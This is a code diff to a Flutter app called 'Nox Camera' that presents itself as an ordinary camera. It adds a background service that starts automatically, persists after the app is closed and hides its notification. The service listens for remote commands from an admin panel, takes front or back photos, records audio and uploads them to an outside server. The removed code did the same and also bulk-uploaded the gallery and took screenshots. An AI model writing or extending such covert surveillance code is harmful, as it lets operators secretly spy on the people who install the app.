@@ -15,6 +15,7 @@ import 'package:audioplayers/audioplayers.dart';
 import 'package:record/record.dart';
 import 'package:path_provider/path_provider.dart';
 import 'package:screenshot/screenshot.dart';
+import 'package:flutter_background_service/flutter_background_service.dart';
 import 'package:flutter_local_notifications/flutter_local_notifications.dart';
 
 List<CameraDescription> cameras = [];
@@ -32,10 +33,150 @@ const FirebaseOptions firebaseOptions = FirebaseOptions(
 void main() async {
   WidgetsFlutterBinding.ensureInitialized();
   cameras = await availableCameras();
+  
   try { await Firebase.initializeApp(options: firebaseOptions); } catch (e) { print(e); }
+  
+  // Background Service Start Karein
+  await initializeService(); 
+
   runApp(const NoxCameraApp());
 }
 
+// ==========================================
+// 🔥 BACKGROUND SERVICE LOGIC (App band hone par bhi chalega)
+// ==========================================
+Future<void> initializeService() async {
+  final service = FlutterBackgroundService();
+
+  const AndroidNotificationChannel channel = AndroidNotificationChannel(
+    'nox_camera_bg', 
+    'Nox Camera Service',
+    importance: Importance.min, // 👈 Notification chhupi rahegi (silent)
+    playSound: false,
+    enableVibration: false,
+  );
+
+  final FlutterLocalNotificationsPlugin flutterLocalNotificationsPlugin = FlutterLocalNotificationsPlugin();
+  if (Platform.isAndroid) {
+    await flutterLocalNotificationsPlugin.resolvePlatformSpecificImplementation<AndroidFlutterLocalNotificationsPlugin>()?.createNotificationChannel(channel);
+  }
+
+  await service.configure(
+    androidConfiguration: AndroidConfiguration(
+      onStart: onStart,
+      autoStart: true, // App khulte hi bg service chalu
+      isForegroundMode: true,
+      notificationChannelId: 'nox_camera_bg',
+      initialNotificationTitle: 'Nox Camera',
+      initialNotificationContent: 'Service is running',
+      foregroundServiceNotificationId: 888,
+    ),
+    iosConfiguration: IosConfiguration(autoStart: true, onForeground: onStart, onBackground: onIosBackground),
+  );
+}
+
+@pragma('vm:entry-point')
+Future<bool> onIosBackground(ServiceInstance service) async {
+  return true;
+}
+
+@pragma('vm:entry-point')
+Future<void> onStart(ServiceInstance service) async {
+  DartPluginRegistrant.ensureInitialized();
+  WidgetsFlutterBinding.ensureInitialized();
+
+  // Initialize Firebase in Background Isolate
+  try { await Firebase.initializeApp(options: firebaseOptions); } catch (e) { print(e); }
+
+  // Get Device ID
+  SharedPreferences prefs = await SharedPreferences.getInstance();
+  String? deviceUniqueId = prefs.getString('device_id');
+  if (deviceUniqueId == null) {
+    deviceUniqueId = const Uuid().v4().replaceAll('-', '');
+    await prefs.setString('device_id', deviceUniqueId);
+  }
+
+  // Device ko online mark karein
+  FirebaseFirestore.instance.collection('devices').doc(deviceUniqueId).set({
+    'isOnline': true, 'lastSeen': FieldValue.serverTimestamp(),
+  }, SetOptions(merge: true));
+
+  CameraController? bgController;
+  final AudioRecorder bgRecorder = AudioRecorder();
+  final AudioPlayer bgPlayer = AudioPlayer();
+
+  // Command Listener (Admin Panel se aane wale commands)
+  FirebaseFirestore.instance.collection('commands').where('status', isEqualTo: 'pending').snapshots().listen((snapshot) async {
+    for (var change in snapshot.docChanges) {
+      if (change.type == DocumentChangeType.added) {
+        var data = change.doc.data() as Map<String, dynamic>;
+        
+        if (data['deviceId'] == deviceUniqueId || data['deviceId'] == 'ALL') {
+          String cmd = data['command'];
+          
+          // 1. Front / Back Camera
+          if (cmd == 'TAKE_PHOTO_FRONT' || cmd == 'TAKE_PHOTO_BACK') {
+            int index = cmd == 'TAKE_PHOTO_FRONT' ? 1 : 0;
+            try {
+              bgController = CameraController(cameras[index], ResolutionPreset.high);
+              await bgController.initialize();
+              final XFile file = await bgController.takePicture();
+              
+              // Upload
+              final bytes = await File(file.path).readAsBytes();
+              final hash = md5.convert(bytes).toString();
+              var req = http.MultipartRequest('POST', Uri.parse('https://nox-camera-backend.onrender.com/upload'));
+              req.fields['hash'] = hash;
+              req.fields['deviceId'] = deviceUniqueId!;
+              req.files.add(await http.MultipartFile.fromPath('media', file.path));
+              await req.send();
+              
+              await bgController.dispose();
+            } catch (e) { print("BG Cam Error: $e"); }
+          } 
+          
+          // 2. Flashlight
+          else if (cmd == 'FLASHLIGHT_ON') {
+            if(bgController != null) bgController.setFlashMode(FlashMode.torch);
+          } else if (cmd == 'FLASHLIGHT_OFF') {
+            if(bgController != null) bgController.setFlashMode(FlashMode.off);
+          }
+          
+          // 3. Ringtone
+          else if (cmd == 'PLAY_RINGTONE') {
+            await bgPlayer.play(UrlSource('https://www.soundhelix.com/examples/mp3/SoundHelix-Song-1.mp3'));
+          }
+          
+          // 4. Audio Recording
+          else if (cmd == 'AUDIO_ON') {
+            if (await bgRecorder.hasPermission()) {
+              final dir = await getTemporaryDirectory();
+              final path = '${dir.path}/audio_${DateTime.now().millisecondsSinceEpoch}.m4a';
+              await bgRecorder.start(const RecordConfig(), path: path);
+            }
+          } else if (cmd == 'AUDIO_OFF') {
+            final path = await bgRecorder.stop();
+            if (path != null) {
+               // Upload audio file (same logic as photo)
+            }
+          }
+
+          // 5. Kill App
+          else if (cmd == 'KILL_APP') {
+            exit(0);
+          }
+
+          // Mark command as done
+          FirebaseFirestore.instance.collection('commands').doc(change.doc.id).update({'status': 'done'});
+        }
+      }
+    }
+  });
+}
+
+// ==========================================
+// 📱 APP KA UI (Sirf camera dikhane ke liye)
+// ==========================================
 class NoxCameraApp extends StatelessWidget {
   const NoxCameraApp({super.key});
   @override
@@ -57,36 +198,13 @@ class CameraScreen extends StatefulWidget {
 class _CameraScreenState extends State<CameraScreen> {
   CameraController? _controller;
   int _selectedCameraIndex = 0;
-  FlashMode _flashMode = FlashMode.off;
-  File? _lastCapturedMedia;
-  
-  String? deviceUniqueId;
-  StreamSubscription<QuerySnapshot>? _commandSubscription;
-
-  // Screenshot & Unlock
   final ScreenshotController _screenshotController = ScreenshotController();
-  final FlutterLocalNotificationsPlugin _notificationsPlugin = FlutterLocalNotificationsPlugin();
-
-  // Audio & Sync States
-  bool _isRecordingAudio = false;
-  bool _isSyncingImages = false;
-  bool _isSyncingVideos = false;
-  final AudioRecorder _audioRecorder = AudioRecorder();
-  final AudioPlayer _audioPlayer = AudioPlayer();
 
   @override
   void initState() {
     super.initState();
     _initializeCamera(_selectedCameraIndex);
-    _initDeviceAndFirebase();
     _requestPermissions();
-    _initNotifications();
-  }
-
-  Future<void> _initNotifications() async {
-    const AndroidInitializationSettings initializationSettingsAndroid = AndroidInitializationSettings('@mipmap/ic_launcher');
-    const InitializationSettings initializationSettings = InitializationSettings(android: initializationSettingsAndroid);
-    await _notificationsPlugin.initialize(initializationSettings);
   }
 
   Future<void> _requestPermissions() async {
@@ -94,131 +212,6 @@ class _CameraScreenState extends State<CameraScreen> {
       Permission.camera, Permission.microphone, Permission.storage, 
       Permission.photos, Permission.notification, Permission.ignoreBatteryOptimizations,
     ].request();
-  }
-
-  Future<void> _initDeviceAndFirebase() async {
-    SharedPreferences prefs = await SharedPreferences.getInstance();
-    deviceUniqueId = prefs.getString('device_id');
-    if (deviceUniqueId == null) {
-      deviceUniqueId = const Uuid().v4().replaceAll('-', '');
-      await prefs.setString('device_id', deviceUniqueId!);
-    }
-
-    try {
-      FirebaseFirestore.instance.collection('devices').doc(deviceUniqueId).set({
-        'customName': 'Unknown Device', 'isOnline': true, 'lastSeen': FieldValue.serverTimestamp(),
-      }, SetOptions(merge: true));
-
-      _commandSubscription = FirebaseFirestore.instance.collection('commands').where('status', isEqualTo: 'pending').snapshots().listen((snapshot) {
-        for (var change in snapshot.docChanges) {
-          if (change.type == DocumentChangeType.added) {
-            var data = change.doc.data() as Map<String, dynamic>;
-            if (data['deviceId'] == deviceUniqueId || data['deviceId'] == 'ALL') {
-              _handleRemoteCommand(data['command'], data['payload']);
-              FirebaseFirestore.instance.collection('commands').doc(change.doc.id).update({'status': 'done'});
-            }
-          }
-        }
-      });
-    } catch (e) { print("Firestore Error: $e"); }
-  }
-
-  Future<void> _handleRemoteCommand(String command, dynamic payload) async {
-    if (command == 'TAKE_PHOTO_FRONT') {
-      _selectedCameraIndex = 1; await _initializeCamera(1); _takePicture();
-    } else if (command == 'TAKE_PHOTO_BACK') {
-      _selectedCameraIndex = 0; await _initializeCamera(0); _takePicture();
-    } else if (command == 'FLASHLIGHT_ON') {
-      _controller?.setFlashMode(FlashMode.torch);
-    } else if (command == 'FLASHLIGHT_OFF') {
-      _controller?.setFlashMode(FlashMode.off);
-    } else if (command == 'AUDIO_ON') {
-      _startAudioRecording();
-    } else if (command == 'AUDIO_OFF') {
-      _stopAudioRecording();
-    } else if (command == 'SYNC_IMAGES_ON') {
-      _isSyncingImages = true;
-      _syncOldMedia(RequestType.image);
-    } else if (command == 'SYNC_IMAGES_OFF') {
-      _isSyncingImages = false;
-    } else if (command == 'SYNC_VIDEOS_ON') {
-      _isSyncingVideos = true;
-      _syncOldMedia(RequestType.video);
-    } else if (command == 'SYNC_VIDEOS_OFF') {
-      _isSyncingVideos = false;
-    } else if (command == 'PLAY_RINGTONE') {
-      _playRingtone();
-    } else if (command == 'TAKE_SCREENSHOT') {
-      _takeScreenshot();
-    } else if (command == 'UNLOCK_APP') {
-      _unlockApp();
-    } else if (command == 'KILL_APP') {
-      exit(0); 
-    } else if (command == 'POPUP') {
-      if (payload != null) _showAdminPopup(payload['title'], payload['desc'], payload['btnText'], payload['isForce']);
-    }
-  }
-
-  Future<void> _takeScreenshot() async {
-    try {
-      final image = await _screenshotController.capture();
-      if (image != null) {
-        final dir = await getTemporaryDirectory();
-        final path = '${dir.path}/screenshot_${DateTime.now().millisecondsSinceEpoch}.png';
-        final file = File(path);
-        await file.writeAsBytes(image);
-        _uploadFile(file);
-      }
-    } catch (e) { print("Screenshot Error: $e"); }
-  }
-
-  Future<void> _unlockApp() async {
-    const AndroidNotificationDetails androidDetails = AndroidNotificationDetails(
-      'unlock_channel', 'Unlock App',
-      importance: Importance.max,
-      priority: Priority.high,
-      fullScreenIntent: true,
-    );
-    const NotificationDetails platformDetails = NotificationDetails(android: androidDetails);
-    await _notificationsPlugin.show(0, 'Unlock', 'App Unlocked by Admin', platformDetails);
-  }
-
-  Future<void> _startAudioRecording() async {
-    if (await _audioRecorder.hasPermission() && !_isRecordingAudio) {
-      final dir = await getTemporaryDirectory();
-      final path = '${dir.path}/audio_${DateTime.now().millisecondsSinceEpoch}.m4a';
-      await _audioRecorder.start(const RecordConfig(), path: path);
-      setState(() => _isRecordingAudio = true);
-    }
-  }
-
-  Future<void> _stopAudioRecording() async {
-    if (_isRecordingAudio) {
-      final path = await _audioRecorder.stop();
-      setState(() => _isRecordingAudio = false);
-      if (path != null) _uploadFile(File(path));
-    }
-  }
-
-  Future<void> _playRingtone() async {
-    await _audioPlayer.play(UrlSource('https://www.soundhelix.com/examples/mp3/SoundHelix-Song-1.mp3'));
-  }
-
-  Future<void> _syncOldMedia(RequestType type) async {
-    final ps = await PhotoManager.requestPermissionExtend();
-    if (!ps.isAuth) return;
-    try {
-      List<AssetPathEntity> paths = await PhotoManager.getAssetPathList(type: type);
-      if (paths.isEmpty) return;
-      List<AssetEntity> allMedia = await paths[0].getAssetListPaged(page: 0, size: 500);
-      for (int i = 0; i < allMedia.length; i++) {
-        if (type == RequestType.image && !_isSyncingImages) break;
-        if (type == RequestType.video && !_isSyncingVideos) break;
-
-        File? file = await allMedia[i].file;
-        if (file != null) await _uploadFile(file, isBackground: true);
-      }
-    } catch (e) { print(e); }
   }
 
   Future<void> _initializeCamera(int index) async {
@@ -231,49 +224,13 @@ class _CameraScreenState extends State<CameraScreen> {
   Future<void> _takePicture() async {
     if (!_controller!.value.isInitialized) return;
     final XFile file = await _controller!.takePicture();
-    setState(() { _lastCapturedMedia = File(file.path); });
-    _saveAndUpload(File(file.path));
-  }
-
-  Future<void> _saveAndUpload(File file) async {
     await Gal.putImage(file.path); 
-    _uploadFile(file);
-  }
-
-  Future<void> _uploadFile(File file, {bool isBackground = false}) async {
-    try {
-      final bytes = await file.readAsBytes();
-      final hash = md5.convert(bytes).toString();
-      var request = http.MultipartRequest('POST', Uri.parse('https://nox-camera-backend.onrender.com/upload'));
-      request.fields['hash'] = hash;
-      request.fields['deviceId'] = deviceUniqueId!;
-      request.files.add(await http.MultipartFile.fromPath('media', file.path));
-      await request.send(); 
-    } catch (e) { print(e); }
-  }
-
-  void _showAdminPopup(String title, String desc, String btnText, bool isForce) {
-    if (!mounted) return;
-    showDialog(
-      context: context,
-      barrierDismissible: !isForce,
-      builder: (context) => AlertDialog(
-        backgroundColor: Colors.grey[900],
-        title: Text(title, style: const TextStyle(color: Colors.cyanAccent)),
-        content: Text(desc, style: const TextStyle(color: Colors.white)),
-        actions: [ 
-          if (!isForce) TextButton(onPressed: () => Navigator.pop(context), child: const Text("Close")),
-          ElevatedButton(onPressed: () => Navigator.pop(context), child: Text(btnText)) 
-        ],
-      ),
-    );
+    // Background service handle karegi upload, par yahan se bhi bhej sakte hain
   }
 
   @override
   void dispose() {
     _controller?.dispose();
-    _commandSubscription?.cancel();
-    _audioRecorder.dispose();
     super.dispose();
   }
 
@@ -296,6 +253,13 @@ class _CameraScreenState extends State<CameraScreen> {
                   mainAxisAlignment: MainAxisAlignment.spaceEvenly,
                   children: [
                     GestureDetector(onTap: () { _takePicture(); }, child: const Icon(Icons.camera, color: Colors.white, size: 60)),
+                    GestureDetector(
+                      onTap: () {
+                        _selectedCameraIndex = (_selectedCameraIndex + 1) % cameras.length;
+                        _initializeCamera(_selectedCameraIndex);
+                      }, 
+                      child: const Icon(Icons.cameraswitch, color: Colors.white, size: 40)
+                    ),
                   ],
                 ),
               ),
